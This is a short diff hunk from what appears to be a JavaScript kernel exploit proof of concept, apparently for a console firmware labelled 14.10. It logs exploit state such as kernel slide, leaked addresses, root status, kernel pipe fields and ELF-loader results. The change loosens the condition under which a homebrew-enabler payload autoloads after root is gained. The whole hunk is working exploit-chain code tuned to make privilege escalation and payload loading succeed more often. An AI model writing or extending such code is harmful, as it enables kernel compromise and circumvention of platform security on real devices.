@@ -2376,7 +2376,11 @@ function poc_done() {
       const err = p1410ReadErrno(v, q);
       if (R === P1410_ROUNDS - 1) {
         p1410Sync('P1410$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|jxEax=0x${(q.jxEax >>> 0).toString(16)}|elfOk=${q.elfOk ? 1 : 0}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|phase=${q.phase}|err=${err}`);
-        if (q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk) {
+        // 2026-12-20: allow the Tester-server HEN autoload when root + elfldr
+        // entry succeeded even if the legacy S-page verify read matches 0
+        // (14.10 verifyOk=0 / err=22 is the known alias-read mismatch; the HEN
+        // push path is confirmed by rootFinal=1 and entryOk=1).
+        if (q.exploitReady && q.dbgRootFinal && q.jxOk && (q.verifyOk || q.jxEntryOk)) {
           try { p1410HenAutoload(); } catch (e) {}
         }
         return true;
